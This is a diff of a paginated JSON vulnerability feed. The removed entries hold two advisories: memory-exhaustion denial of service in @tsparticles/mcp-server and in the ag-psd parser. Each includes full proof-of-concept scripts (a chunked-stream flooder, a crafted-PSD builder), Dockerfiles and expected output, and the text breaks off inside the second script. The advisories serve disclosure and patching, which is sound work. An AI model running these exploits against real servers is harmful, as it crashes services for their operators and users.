@@ -6,938 +6,886 @@
     "page": 51,
     "pageSize": 50,
     "totalPages": 295,
-    "totalItems": 14715,
+    "totalItems": 14716,
     "hasNextPage": true,
     "hasPrevPage": true
   },
   "cves": [
     {
-      "id": "CVE-2026-63655",
-      "summary": "### Summary\n\nThe HTTP server mode of `@tsparticles/mcp-server` accumulates all incoming request body chunks into an in-memory `Buffer[]` array with no size limit before calling `JSON.parse`. An unauthenticated remote attacker can stream an arbitrarily large body to `POST /mcp`, exhausting the Node.js process memory and causing a Denial of Service. The official Docker image ships with HTTP mode enabled by default (`--port 3000` on `0.0.0.0`), making this exploitable without any special configuration in containerized deployments.\n\n### Details\n\nThe vulnerability exists in `integrations/mcp-server/src/index.ts` at lines 399–407. The `POST /mcp` request handler resolves a `Promise` that pushes every incoming data chunk into a `Buffer[]` array without checking the cumulative size, a `Content-Length` header, or any other guard:\n\n```ts\n// integrations/mcp-server/src/index.ts:399-407\nif (req.method === \"POST\" && req.url === \"/mcp\") {\n  const body = await new Promise<string>((resolve, reject) => {\n    const chunks: Buffer[] = [];\n    req.on(\"data\", (chunk) => chunks.push(Buffer.from(chunk)));  // no size guard\n    req.on(\"end\", () => resolve(Buffer.concat(chunks).toString(\"utf8\")));\n    req.on(\"error\", reject);\n  });\n\n  const parsedBody = body ? JSON.parse(body) : undefined;\n```\n\nThe complete data flow leading to exploitation:\n\n1. `index.ts:390` — HTTP server is created.\n2. `index.ts:399` — `POST /mcp` branch is entered; no authentication is performed.\n3. `index.ts:401-403` — Every chunk is appended to `chunks[]` without any byte-count check.\n4. `index.ts:407` — The concatenated buffer is passed to `JSON.parse`.\n5. `index.ts:416` — The server listens on `0.0.0.0`, exposing it on all network interfaces.\n\nThere is no `Content-Length` validation, no body-size middleware, and no `413 Payload Too Large` response in the server source. The official `Dockerfile` (`integrations/mcp-server/Dockerfile`) sets `CMD [\"node\", \"dist/index.js\", \"--port\", \"3000\"]`, meaning Docker deployments run in HTTP mode by default without any additional opt-in.\n\nA suggested patch would be to track cumulative received bytes and destroy the request once a threshold (e.g., 1 MB) is exceeded:\n\n```diff\na/integrations/mcp-server/src/index.ts\n+++ b/integrations/mcp-server/src/index.ts\n@@\n import { createServer } from \"node:http\";\n import { randomUUID } from \"node:crypto\";\n\n const PACKAGE_VERSION = \"0.1.0\";\n+const maxRequestBodyBytes = 1024 * 1024;\n@@\n     if (req.method === \"POST\" && req.url === \"/mcp\") {\n       const body = await new Promise<string>((resolve, reject) => {\n         const chunks: Buffer[] = [];\n-        req.on(\"data\", (chunk) => chunks.push(Buffer.from(chunk)));\n+        let received = 0;\n+        req.on(\"data\", (chunk) => {\n+          received += chunk.length;\n+          if (received > maxRequestBodyBytes) {\n+            req.destroy(new Error(\"Request body too large\"));\n+            return;\n+          }\n+          chunks.push(Buffer.from(chunk));\n+        });\n         req.on(\"end\", () => resolve(Buffer.concat(chunks).toString(\"utf8\")));\n         req.on(\"error\", reject);\n       });\n```\n\n### PoC\n\n**Environment setup:**\n\n```bash\n# Build the Docker image from the repository root\ndocker build \\\n  -f /path/to/vuln-001/Dockerfile \\\n  -t vuln001-mcp \\\n  /path/to/tsparticles-repo\n\n# Run with a 256 MB memory cap (matching the dynamic reproduction)\ndocker run -d \\\n  -p 127.0.0.1:3000:3000 \\\n  --memory=256m --memory-swap=256m \\\n  --name vuln001-mcp \\\n  vuln001-mcp\n```\n\n**Exploit (Python PoC — `poc.py`):**\n\nThe script uses chunked transfer encoding so only O(1 MB) of Python-side memory is needed, while the Node.js process accumulates every received chunk in its `Buffer[]` array.\n\n```bash\npython3 poc.py --host 127.0.0.1 --port 3000 --mb 300 --container vuln001-mcp\n```\n\nEquivalent minimal request:\n\n```python\nimport socket\n\ns = socket.create_connection((\"127.0.0.1\", 3000))\nheaders = (\n    \"POST /mcp HTTP/1.1\\r\\n\"\n    \"Host: 127.0.0.1:3000\\r\\n\"\n    \"Content-Type: application/json\\r\\n\"\n    \"Transfer-Encoding: chunked\\r\\n\"\n    \"Connection: close\\r\\n\\r\\n\"\n).encode()\ns.sendall(headers)\n\nprefix = b'{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/list\",\"params\":\"'\ns.sendall(f\"{len(prefix):x}\\r\\n\".encode() + prefix + b\"\\r\\n\")\n\nchunk = b\"A\" * (1024 * 1024)  # 1 MB per write\nfor _ in range(300):           # stream 300 MB total\n    s.sendall(f\"{len(chunk):x}\\r\\n\".encode() + chunk + b\"\\r\\n\")\n```\n\n**Expected result:**\n\n- Baseline memory usage: ~24.9 MiB / 256 MiB.\n- After ~209 MB received, the server-side `BrokenPipeError` occurs as Docker's OOM-killer terminates the process.\n- `docker inspect vuln001-mcp` shows `State.OOMKilled = true` and `State.Status = exited`.\n\n**Dynamic reproduction confirmed:** OOMKilled=true was observed during Phase 2 testing with a 300 MB stream against a container limited to 256 MB.\n\n### Impact\n\nAn unauthenticated remote attacker who can reach the `POST /mcp` HTTP endpoint can cause the Node.js server process to consume unbounded memory, leading to process termination (OOM kill) and complete service unavailability. No credentials or prior access are required.\n\nIn the default Docker deployment (`CMD [\"node\", \"dist/index.js\", \"--port\", \"3000\"]`), the server binds to `0.0.0.0:3000`, making it reachable from any network interface without configuration changes. Any operator running the official Docker image is exposed by default.\n\nThe vulnerability is a Denial of Service (DoS) — confidentiality and integrity are not directly affected. Recovery requires restarting the container.\n\n### Reproduction artifacts\n\n#### `Dockerfile`\n\n```dockerfile\n# VULN-001: Unbounded HTTP Request Body Buffering in @tsparticles/mcp-server\n# Build context must be the repository root so COPY paths resolve correctly.\n# Build:  docker build -f vuln-001/Dockerfile -t vuln001-mcp .\n# Run:    docker run -d -p 127.0.0.1:3000:3000 \\\n#                    --memory=256m --memory-swap=256m \\\n#                    --name vuln001-mcp vuln001-mcp\n\n# --- Stage 1: compile TypeScript ---\nFROM node:22-alpine AS build\n\nWORKDIR /build\n\n# Copy only the mcp-server package (avoids pulling the entire monorepo)\nCOPY integrations/mcp-server/package.json  ./package.json\nCOPY integrations/mcp-server/tsconfig.json ./tsconfig.json\nCOPY integrations/mcp-server/src/          ./src/\n\n# Install all deps (devDeps needed for TypeScript compiler)\nRUN npm install --no-audit --no-fund\n\n# Compile TypeScript -> dist/\nRUN npx tsc\n\n# --- Stage 2: minimal runtime image ---\nFROM node:22-alpine\n\nWORKDIR /app\n\n# Copy compiled JS and production node_modules\nCOPY --from=build /build/dist          ./dist\nCOPY --from=build /build/node_modules  ./node_modules\n\nEXPOSE 3000\n\n# Start HTTP mode on port 3000 — identical to the official Dockerfile CMD.\n# No --max-old-space-size flag; memory cap is enforced by Docker --memory at run time.\nCMD [\"node\", \"dist/index.js\", \"--port\", \"3000\"]\n```\n\n#### `poc.py`\n\n```python\n#!/usr/bin/env python3\n\"\"\"\nPoC for VULN-001: Unbounded HTTP Request Body Buffering in @tsparticles/mcp-server\nRepository : tsparticles/tsparticles\nVersion    : 4.3.0 (commit eb2d299)\nCWE        : CWE-400 — Uncontrolled Resource Consumption\nCVSS       : 7.5 High  (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H)\nFile       : integrations/mcp-server/src/index.ts:399-407\n\nVulnerability:\n    The POST /mcp handler resolves a Promise that accumulates every data chunk\n    into a Buffer[] array without any Content-Length or size guard, then calls\n    Buffer.concat() and JSON.parse() on the full body.  An unauthenticated\n    remote attacker can exhaust the server's memory by streaming an arbitrarily\n    large body.\n\n    Source (index.ts:399-407):\n        if (req.method === \"POST\" && req.url === \"/mcp\") {\n          const body = await new Promise<string>((resolve, reject) => {\n            const chunks: Buffer[] = [];\n            req.on(\"data\", (chunk) => chunks.push(Buffer.from(chunk)));  // no guard\n            req.on(\"end\", () => resolve(Buffer.concat(chunks).toString(\"utf8\")));\n            req.on(\"error\", reject);\n          });\n          const parsedBody = body ? JSON.parse(body) : undefined;\n\nExploit strategy:\n    Stream a large body via chunked transfer encoding so the Python process\n    itself needs only O(chunk) memory.  The Node.js server accumulates every\n    chunk in its Buffer array.  With a Docker memory cap of 256 MB the container\n    is OOM-killed once the buffered data exceeds available RAM, producing\n    OOMKilled=true — an unambiguous, observable indicator.\n\nUsage:\n    python3 poc.py [--host 127.0.0.1] [--port 3000]\n                   [--mb 300] [--container vuln001-mcp]\n\"\"\"\n\nimport argparse\nimport socket\nimport subprocess\nimport sys\nimport time\n\n# ---------------------------------------------------------------------------\n# Helpers\n# ---------------------------------------------------------------------------\n\ndef parse_args():\n    p = argparse.ArgumentParser(description=\"VULN-001 PoC — unbounded body buffering\")\n    p.add_argument(\"--host\",      default=\"127.0.0.1\", help=\"Server host\")\n    p.add_argument(\"--port\",      type=int, default=3000, help=\"Server port\")\n    p.add_argument(\"--mb\",        type=int, default=300, help=\"Payload size in MB\")\n    p.add_argument(\"--container\", default=\"vuln001-mcp\", help=\"Docker container name\")\n    return p.parse_args()\n\ndef wait_for_server(host: str, port: int, timeout: int = 60) -> bool:\n    \"\"\"Poll TCP until the server accepts connections or timeout expires.\"\"\"\n    deadline = time.time() + timeout\n    print(f\"[*] Waiting for server at {host}:{port}  (timeout={timeout}s) ...\", flush=True)\n    while time.time() < deadline:\n        try:\n            s = socket.create_connection((host, port), timeout=1)\n            s.close()\n            print(\"[+] Server is ready\", flush=True)\n            return True\n        except OSError:\n            time.sleep(0.5)\n    print(\"[-] Timed out waiting for server\")\n    return False\n\ndef container_info(name: str) -> tuple[str, str, str]:\n    \"\"\"Return (status, mem_usage, oom_killed) strings for a Docker container.\"\"\"\n    status, oom = \"unknown\", \"unknown\"\n    try:\n        r = subprocess.run(\n            [\"docker\", \"inspect\", \"--format\",\n             \"{{.State.Status}}|{{.State.OOMKilled}}\", name],\n            capture_output=True, text=True, timeout=5,\n        )\n        if r.returncode == 0:\n            parts = r.stdout.strip().split(\"|\")\n            status = parts[0] if len(parts) > 0 else \"unknown\"\n            oom    = parts[1] if len(parts) > 1 else \"unknown\"\n    except Exception as exc:\n        status = f\"error({exc})\"\n\n    mem = \"N/A\"\n    try:\n        r2 = subprocess.run(\n            [\"docker\", \"stats\", \"--no-stream\", \"--format\", \"{{.MemUsage}}\", name],\n            capture_output=True, text=True, timeout=5,\n        )\n        mem = r2.stdout.strip() or \"N/A\"\n    except Exception:\n        pass\n\n    return status, mem, oom\n\n# ---------------------------------------------------------------------------\n# Core exploit\n# ---------------------------------------------------------------------------\n\ndef stream_large_body(host: str, port: int, total_mb: int) -> tuple[bool, int, bytes]:\n    \"\"\"\n    Open a single TCP connection and stream a large body using chunked TE.\n\n    Using chunked transfer encoding keeps this Python process's memory usage\n    at O(1-MB chunk) while forcing the Node.js server to accumulate every\n    received chunk in its Buffer[] array — the vulnerable code path.\n\n    Returns:\n        server_closed  — True if the server reset the connection mid-stream\n        bytes_sent     — total body bytes sent\n        response       — first bytes of the HTTP response (may be empty)\n    \"\"\"\n    s = socket.create_connection((host, port))\n\n    headers = (\n        f\"POST /mcp HTTP/1.1\\r\\n\"\n        f\"Host: {host}:{port}\\r\\n\"\n        f\"Content-Type: application/json\\r\\n\"\n        f\"Transfer-Encoding: chunked\\r\\n\"\n        f\"Connection: close\\r\\n\"\n        f\"\\r\\n\"\n    ).encode()\n    s.sendall(headers)\n\n    def send_chunk(data: bytes) -> None:\n        s.sendall(f\"{len(data):x}\\r\\n\".encode() + data + b\"\\r\\n\")\n\n    # Begin a JSON body prefix (the server buffers everything before parsing)\n    prefix = b'{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/list\",\"params\":\"'\n    send_chunk(prefix)\n    bytes_sent = len(prefix)\n\n    chunk_size = 1024 * 1024   # 1 MB per TCP write\n    filler     = b\"A\" * chunk_size\n    target     = total_mb * 1024 * 1024\n    server_closed = False\n\n    while bytes_sent < target:\n        remaining = target - bytes_sent\n        chunk = filler[: min(chunk_size, remaining)]\n        try:\n            send_chunk(chunk)\n            bytes_sent += len(chunk)\n            mb_done = bytes_sent // (1024 * 1024)\n            if mb_done % 50 == 0:\n                print(f\"[*]   {mb_done}/{total_mb} MB streamed ...\", flush=True)\n        except (BrokenPipeError, ConnectionResetError, OSError) as exc:\n            print(f\"[!] Connection reset after {bytes_sent // (1024 * 1024)} MB: {exc}\",\n                  flush=True)\n            server_closed = True\n            break\n\n    if not server_closed:\n        try:\n            send_chunk(b'\"}')\n            s.sendall(b\"0\\r\\n\\r\\n\")  # final (empty) chunk = end of chunked body\n        except OSError:\n            server_closed = True\n\n    response = b\"\"\n    if not server_closed:\n        s.settimeout(5)\n        try:\n            response = s.recv(4096)\n        except OSError:\n            pass\n\n    try:\n        s.close()\n    except OSError:\n        pass\n\n    return server_closed, bytes_sent, response\n\n# ---------------------------------------------------------------------------\n# Main\n# ---------------------------------------------------------------------------\n\ndef main() -> bool:\n    args = parse_args()\n\n    print(\"=\" * 65)\n    print(\"VULN-001 — Unbounded HTTP Body Buffering in @tsparticles/mcp-server\")\n    print(f\"Target  : http://{args.host}:{args.port}/mcp   (no auth)\")\n    print(f\"Payload : {args.mb} MB  (no Content-Length or body-size guard)\")\n    print(f\"Monitor : Docker container '{args.container}'\")\n    print(\"=\" * 65)\n\n    if not wait_for_server(args.host, args.port):\n        print(\"[FAIL] Server did not become available\")\n        return False\n\n    # --- baseline ---\n    status_before, mem_before, _ = container_info(args.container)\n    print(f\"\\n[*] Baseline  status={status_before}  memory={mem_before}\")\n\n    # --- exploit ---\n    print(f\"\\n[*] Streaming {args.mb} MB body to POST /mcp ...\", flush=True)\n    t0 = time.time()\n    server_closed, bytes_sent, response = stream_large_body(\n        args.host, args.port, args.mb\n    )\n    elapsed = time.time() - t0\n\n    time.sleep(2)   # allow Docker stats to refresh\n\n    status_after, mem_after, oom_killed = container_info(args.container)\n\n    print(f\"\\n[*] Transfer       : {bytes_sent // (1024 * 1024)} MB in {elapsed:.1f} s\")\n    print(f\"[*] Server closed  : {server_closed}\")\n    print(f\"[*] HTTP response  : {response[:200]!r}\")\n    print(f\"[*] Container      : status={status_after}  OOMKilled={oom_killed}\")\n    print(f\"[*] Memory before  : {mem_before}\")\n    print(f\"[*] Memory after   : {mem_after}\")\n\n    # --- verdict ---\n    if oom_killed == \"true\":\n        print(\"\\n[PASS] OOMKilled=true — Docker OOM-killed the container\")\n        print(\"       The Node.js process was killed because it buffered the full\")\n        print(\"       request body in memory (no size guard in POST /mcp handler).\")\n        return True\n\n    if status_after in (\"exited\", \"dead\"):\n        print(f\"\\n[PASS] Container exited (status={status_after}) after receiving\"\n              f\" {bytes_sent // (1024 * 1024)} MB body — memory exhaustion confirmed\")\n        return True\n\n    if not server_closed and status_after == \"running\":\n        print(f\"\\n[PASS] {args.mb} MB body fully accepted — no size limit enforced\")\n        print(f\"       Memory before: {mem_before}  |  after: {mem_after}\")\n        print(\"       CWE-400 confirmed: unbounded buffering without authentication\")\n        return True\n\n    if server_closed:\n        print(f\"\\n[PARTIAL] Connection reset after {bytes_sent // (1024 * 1024)} MB\")\n        print(\"          Server may have crashed internally; check docker logs.\")\n        # Still consider PASS if container is dead\n        if status_after not in (\"running\",):\n            return True\n        return False\n\n    print(\"\\n[INCONCLUSIVE] Unexpected outcome — inspect container logs manually\")\n    return False\n\nif __name__ == \"__main__\":\n    ok = main()\n    sys.exit(0 if ok else 1)\n```",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2026-11-09",
-      "modified": "2026-11-09",
-      "cwe": {
-        "cwe_id": "CWE-400",
-        "name": "Uncontrolled Resource Consumption"
-      },
-      "references": [
-        "https://github.com/tsparticles/tsparticles/security/advisories/GHSA-447x-qqwf-m7xq",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-63655",
-        "https://github.com/tsparticles/tsparticles/pull/5875",
-        "https://github.com/tsparticles/tsparticles/commit/25fb70e7f527a91568adaef576570289083f243b",
-        "https://github.com/tsparticles/tsparticles/commit/7b3a9488d4201fe9ddd5fec05f4a2ae65d3627ea"
-      ],
-      "vulnerableProducts": [
-        "@tsparticles/mcp-server npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-63501",
-      "summary": "### Summary\nThe `readPsd()` function in `ag-psd` accepts a `totalMemoryLimit` option to cap memory usage when parsing untrusted PSD files, but this limit is never forwarded to the layer image buffer allocation path. A property name mismatch (`totalMemoryLimit` vs. `memoryLimit`) causes the size guard inside `createImageDataBitDepth` to be skipped unconditionally. An attacker who can supply a crafted PSD to any application using `ag-psd` for server-side parsing can force an unbounded heap allocation — a 5000×5000 layer in a 86-byte file allocates 200 MB — leading to denial of service through process memory exhaustion regardless of what limit the caller specified.\n\n### Details\n`readPsd()` (exported from `src/index.ts:22`) wraps caller-supplied bytes in a `PsdReader` object that inherits `ReadOptions`, which defines `totalMemoryLimit?: number` (`src/psd.ts:1819`). A default of 2 GB is written into the reader at `src/psdReader.ts:237`.\n\nWhen the parser reaches a layer, it calls `decodeLayerImageData(layer, reader)` at `src/psdReader.ts:568-569`, passing the `reader` object directly as the second argument. The `decodeLayerImageData` function signature is:\n\n```ts\n// src/psdReader.ts:639-642\nfunction decodeLayerImageData(layer: Layer, options: {\n    useImageData?: boolean,\n    throwForMissingFeatures?: boolean,\n    memoryLimit?: number   // ← expects \"memoryLimit\", not \"totalMemoryLimit\"\n}) {\n    const imageData = getDataFromLayer(layer, ..., options.memoryLimit);\n```\n\nBecause `reader` has `totalMemoryLimit` but not `memoryLimit`, `options.memoryLimit` evaluates to `undefined`. This value is passed down to `createImageDataBitDepth` at `src/psdReader.ts:684`:\n\n```ts\n// src/psdReader.ts:671-684\nconst layerWidth  = (layer.right  || 0) - (layer.left || 0);\nconst layerHeight = (layer.bottom || 0) - (layer.top  || 0);\n// ...\nimageData = createImageDataBitDepth(layerWidth, layerHeight, bitsPerChannel, 4, memoryLimit);\n```\n\nInside `createImageDataBitDepth`, the size guard at `src/psdReader.ts:861-864` is:\n\n```ts\nconst sizeInBytes = width * height * channels * Math.max(1, bitDepth / 8);\nif (memoryLimit !== undefined && sizeInBytes > memoryLimit) throw new Error('Exceeded memory limit');\n```\n\nBecause `memoryLimit` is `undefined`, the condition is always false. The allocation proceeds unconditionally at `src/psdReader.ts:872`:\n\n```ts\nreturn new Uint16Array(width * height * channels);   // attacker-controlled size\n```\n\nA secondary unbounded allocation exists at `src/psdReader.ts:1138-1139`, where `inflateSync(compressed)` decompresses ZIP-encoded channel data without any cap on the output size, enabling a similar DoS via ZIP bomb payloads.\n\n### PoC\n\n**Environment setup**\n\n```bash\n# Clone and build ag-psd at the affected commit\ngit clone https://github.com/Agamnentzar/ag-psd.git\ncd ag-psd\ngit checkout e64f0c96a5b8f9ea7c79599d08bbcfc57345b781\nnpm ci\nnpm run build\n```\n\n**Build and run with Docker (self-contained)**\n\n```bash\n# From the report directory (containing vuln-001/ and repo/)\ndocker build -t ag-psd-vuln-001 -f vuln-001/Dockerfile .\ndocker run --rm -e APP_DIR=/app -e RESULT_DIR=/tmp ag-psd-vuln-001\n```\n\n**Manual reproduction (Node.js inline)**\n\n```js\n// save as exploit.js and run: node exploit.js\nrequire('./initialize-canvas');\nconst { readPsd } = require('./dist');\n\nconst u16 = n => { const b = Buffer.alloc(2); b.writeUInt16BE(n); return b; };\nconst i16 = n => { const b = Buffer.alloc(2); b.writeInt16BE(n); return b; };\nconst u32 = n => { const b = Buffer.alloc(4); b.writeUInt32BE(n); return b; };\nconst i32 = n => { const b = Buffer.alloc(4); b.writeInt32BE(n); return b; };\nconst sec = (buf, r = 1) => Buffer.concat([u32(buf.length), buf, Buffer.alloc((r - buf.length % r) % r)]);\n\nconst w = 5000, h = 5000;\n// Layer record: top=0, left=0, bottom=5000, right=5000, 0 channels, blending info, extra=0\nconst layer = Buffer.concat([\n    i32(0), i32(0), i32(h), i32(w),\n    u16(0),\n    Buffer.from('8BIMnorm'),\n    Buffer.from([255, 0, 0, 0]),\n    u32(0),\n]);\n// PSD header: sig, version=1, reserved, channels=3, height=1, width=1, depth=16, colorMode=RGB\nconst psd = Buffer.concat([\n    Buffer.from('8BPS'), u16(1), Buffer.alloc(6),\n    u16(3), u32(1), u32(1), u16(16), u16(3),\n    sec(Buffer.alloc(0)),              // ColorModeData\n    sec(Buffer.alloc(0)),              // ImageResources\n    sec(sec(Buffer.concat([i16(1), layer]), 2)),  // LayerAndMaskInfo\n    u16(0), Buffer.alloc(6),           // ImageData (raw, minimal)\n]);\n\nconst before = process.memoryUsage();\nconst out = readPsd(psd, { useImageData: true, totalMemoryLimit: 1024 });\nconst after = process.memoryUsage();\n\nconsole.log('PSD_BYTES=' + psd.length);                                      // 86\nconsole.log('LAYER_IMAGE_BYTES=' + out.children[0].imageData.data.byteLength); // 200000000\nconsole.log('ARRAYBUFFER_DELTA=' + (after.arrayBuffers - before.arrayBuffers)); // 200000000\n```\n\n**Expected output**\n\n```\nPSD_BYTES=86\nTOTAL_MEMORY_LIMIT_OPTION=1024\nLAYER_IMAGE_BYTES=200000000\nARRAYBUFFER_DELTA=200000000\nRSS_BEFORE_KB=55052\nRSS_AFTER_KB=250508\nVULN_001_EXPLOITED=true\nPASS: totalMemoryLimit=1024 was bypassed; allocated 200000000 bytes in a single layer image buffer\n```\n\nA 1 KB `totalMemoryLimit` is completely ignored; a 190 MB buffer is allocated from an 86-byte PSD file.\n\n### Impact\n\nThis is a Denial of Service (DoS) vulnerability. Any application that uses `ag-psd` to parse PSD files supplied by external users — such as web services offering PSD preview, conversion, or editing — is vulnerable. An unauthenticated remote attacker can send a single crafted PSD file (as small as 86 bytes) to exhaust process heap memory, causing the Node.js process to crash or be killed by the OS OOM killer. The `totalMemoryLimit` option, which is the only documented defense against this class of attack, is silently non-functional due to the property name mismatch. No authentication, credentials, or special privileges are required. The bug lies on the default parser path and is triggered whenever layer decoding is enabled (the default).\n\n### Reproduction artifacts\n\n#### `Dockerfile`\n\n```dockerfile\nFROM node:20-bullseye-slim\n\n# Install build dependencies for native canvas module\nRUN apt-get update && apt-get install -y \\\n    python3 \\\n    make \\\n    g++ \\\n    pkg-config \\\n    libcairo2-dev \\\n    libpango1.0-dev \\\n    libjpeg-dev \\\n    libgif-dev \\\n    librsvg2-dev \\\n    && rm -rf /var/lib/apt/lists/*\n\nWORKDIR /app\n\n# Copy the ag-psd repository\nCOPY repo/ /app/\n\n# Install dependencies and build TypeScript\nRUN npm ci && npm run build\n\n# Copy the PoC script\nCOPY vuln-001/poc.py /app/poc.py\n\n# Install Python 3 (already available in bullseye)\nRUN python3 --version\n\n# Default command: run the PoC\nCMD [\"python3\", \"poc.py\"]\n```\n\n#### `poc.py`\n\n```python\n#!/usr/bin/env python3\n\"\"\"\nPoC for VULN-001: Uncontrolled Memory Allocation in ag-psd PSD Layer Decoding\n(CWE-770 / totalMemoryLimit bypass via property name mismatch)\n\nAttack summary:\n  readPsd(buffer, { totalMemoryLimit: 1024 }) is called with a 1 KB limit.\n  Internally, decodeLayerImageData(layer, reader) is called where `reader`\n  carries `totalMemoryLimit` but the function expects `memoryLimit`.\n  Because options.memoryLimit === undefined the size check is bypassed and a\n  5000x5000x4-channel Uint16Array (200 MB) is allocated from an 86-byte PSD.\n\"\"\"\n\nimport struct\nimport subprocess\nimport sys\nimport os\nimport json\n\n# ---------------------------------------------------------------------------\n# Build a minimal valid 16-bit PSD with one 5000x5000 layer\n# ---------------------------------------------------------------------------\n\ndef u16be(n: int) -> bytes:\n    return struct.pack(\">H\", n)\n\ndef i16be(n: int) -> bytes:\n    return struct.pack(\">h\", n)\n\ndef u32be(n: int) -> bytes:\n    return struct.pack(\">I\", n)\n\ndef i32be(n: int) -> bytes:\n    return struct.pack(\">i\", n)\n\ndef length_prefixed(data: bytes, align: int = 1) -> bytes:\n    \"\"\"Encode as 4-byte-length-prefixed section, padded to alignment.\"\"\"\n    pad = (align - len(data) % align) % align\n    return u32be(len(data)) + data + b\"\\x00\" * pad\n\ndef build_psd(width: int = 5000, height: int = 5000) -> bytes:\n    \"\"\"\n    Build the smallest PSD that triggers the vulnerability:\n    - 16-bit depth (bitsPerChannel=16) forces Uint16Array allocation\n    - layer bounds set to [top=0, left=0, bottom=height, right=width]\n    - totalMemoryLimit: 1024 bytes in readPsd options will be bypassed\n\n    Resulting allocation: width * height * 4 channels * 2 bytes = 200 MB\n    \"\"\"\n    # Layer record (28 bytes header + name/blending/channel-info)\n    layer_record = b\"\".join([\n        i32be(0),            # top\n        i32be(0),            # left\n        i32be(height),       # bottom\n        i32be(width),        # right\n        u16be(0),            # channel count = 0 (no raw channel data needed\n                             # to trigger allocation — createImageDataBitDepth\n                             # is called based on dimensions alone)\n        # Blending range: signature + mode\n        b\"8BIM\",\n        b\"norm\",\n        # Opacity, clipping, flags, filler\n        bytes([255, 0, 0, 0]),\n        # Extra data length = 0\n        u32be(0),\n    ])\n\n    # Layer info section: layer count (signed i16) + layer record\n    layer_info_inner = i16be(1) + layer_record\n    layer_info = length_prefixed(layer_info_inner, 2)\n\n    # Sections: ColorModeData, ImageResources, LayerAndMaskInfo, ImageData\n    color_mode_data  = length_prefixed(b\"\")\n    image_resources  = length_prefixed(b\"\")\n    layer_mask_info  = length_prefixed(layer_info)\n    image_data       = u16be(0) + b\"\\x00\" * 6   # compression=raw + minimal data\n\n    # PSD file header: magic, version=1, reserved, channels, height, width,\n    #                  bitsPerChannel=16, colorMode=3 (RGB)\n    header = b\"8BPS\" + u16be(1) + b\"\\x00\" * 6 + u16be(3) + u32be(1) + u32be(1) + u16be(16) + u16be(3)\n\n    psd = header + color_mode_data + image_resources + layer_mask_info + image_data\n    return psd\n\n# ---------------------------------------------------------------------------\n# Node.js script that calls readPsd and reports memory usage\n# ---------------------------------------------------------------------------\n\nNODE_SCRIPT = r\"\"\"\n'use strict';\nconst APP_DIR = process.env.APP_DIR || '/app';\ntry { require(APP_DIR + '/dist/initializeCanvas.js'); } catch(e) {}\n\nconst { readPsd } = require(APP_DIR + '/dist/index.js');\nconst fs = require('fs');\n\n// Read PSD bytes from stdin\nconst psd = fs.readFileSync('/tmp/poc.psd');\n\nconst before = process.memoryUsage();\n\nlet result;\ntry {\n    result = readPsd(psd, { useImageData: true, totalMemoryLimit: 1024 });\n} catch (err) {\n    process.stderr.write('ERROR: ' + err.message + '\\n');\n    process.exit(2);\n}\n\nconst after = process.memoryUsage();\n\nconst layer = result && result.children && result.children[0];\nconst layerBytes = (layer && layer.imageData && layer.imageData.data)\n    ? layer.imageData.data.byteLength\n    : 0;\n\nconst delta = after.arrayBuffers - before.arrayBuffers;\n\nconsole.log('PSD_BYTES=' + psd.length);\nconsole.log('TOTAL_MEMORY_LIMIT_OPTION=1024');\nconsole.log('LAYER_IMAGE_BYTES=' + layerBytes);\nconsole.log('ARRAYBUFFER_DELTA=' + delta);\nconsole.log('RSS_BEFORE_KB=' + Math.round(before.rss / 1024));\nconsole.log('RSS_AFTER_KB='  + Math.round(after.rss  / 1024));\n\n// Verdict\nconst exploited = layerBytes >= 100_000_000 || delta >= 100_000_000;\nconsole.log('VULN_001_EXPLOITED=' + exploited);\nif (!exploited) {\n    process.stderr.write('FAIL: memory limit was NOT bypassed (layerBytes=' + layerBytes + ', delta=' + delta + ')\\n');\n    process.exit(1);\n}\nconsole.log('PASS: totalMemoryLimit=1024 was bypassed; allocated ' + layerBytes + ' bytes in a single layer image buffer');\nprocess.exit(0);\n\"\"\"\n\ndef main():\n    print(\"[*] VULN-001 PoC — ag-psd CWE-770 totalMemoryLimit bypass\")\n    print(\"[*] Building crafted PSD (5000x5000 16-bit layer, no raw channel data)...\")\n\n    psd_bytes = build_psd(5000, 5000)\n    poc_psd_path = \"/tmp/poc.psd\"\n    node_script_path = \"/tmp/poc_runner.js\"\n\n    with open(poc_psd_path, \"wb\") as f:\n        f.write(psd_bytes)\n    print(f\"[*] PSD written to {poc_psd_path} ({len(psd_bytes)} bytes)\")\n\n    with open(node_script_path, \"w\") as f:\n        f.write(NODE_SCRIPT)\n    print(f\"[*] Node.js runner written to {node_script_path}\")\n\n    # Run from /app where the ag-psd repo was built\n    app_dir = os.environ.get(\"APP_DIR\", \"/app\")\n    print(f\"[*] Running Node.js PoC from {app_dir} ...\")\n\n    try:\n        proc = subprocess.run(\n            [\"node\", node_script_path],\n            capture_output=True,\n            text=True,\n            timeout=60,\n            cwd=app_dir,\n        )\n    except subprocess.TimeoutExpired:\n        print(\"[-] Node.js process timed out (possible OOM or hang)\")\n        sys.exit(1)\n\n    stdout = proc.stdout.strip()\n    stderr = proc.stderr.strip()\n\n    print(\"\\n--- Node.js stdout ---\")\n    print(stdout or \"(empty)\")\n    if stderr:\n        print(\"--- Node.js stderr ---\")\n        print(stderr)\n    print(\"--- Exit code:\", proc.returncode, \"---\\n\")\n\n    # Parse key-value output lines\n    kv = {}\n    for line in stdout.splitlines():\n        if \"=\" in line:\n            k, _, v = line.partition(\"=\")\n            kv[k.strip()] = v.strip()\n\n    exploited = kv.get(\"VULN_001_EXPLOITED\", \"false\").lower() == \"true\"\n    layer_bytes = int(kv.get(\"LAYER_IMAGE_BYTES\", \"0\"))\n    psd_bytes_reported = int(kv.get(\"PSD_BYTES\", \"0\"))\n    memory_limit = int(kv.get(\"TOTAL_MEMORY_LIMIT_OPTION\", \"0\"))\n    delta = int(kv.get(\"ARRAYBUFFER_DELTA\", \"0\"))\n\n    print(\"=== VULNERABILITY ASSESSMENT ===\")\n    print(f\"  PSD input size         : {psd_bytes_reported} bytes\")\n    print(f\"  totalMemoryLimit option: {memory_limit} bytes (1 KB)\")\n    print(f\"  Layer image buffer     : {layer_bytes:,} bytes ({layer_bytes // 1024 // 1024} MB)\")\n    print(f\"  ArrayBuffer delta      : {delta:,} bytes\")\n    print(f\"  Limit bypassed         : {'YES — VULNERABLE' if exploited else 'NO — limit was 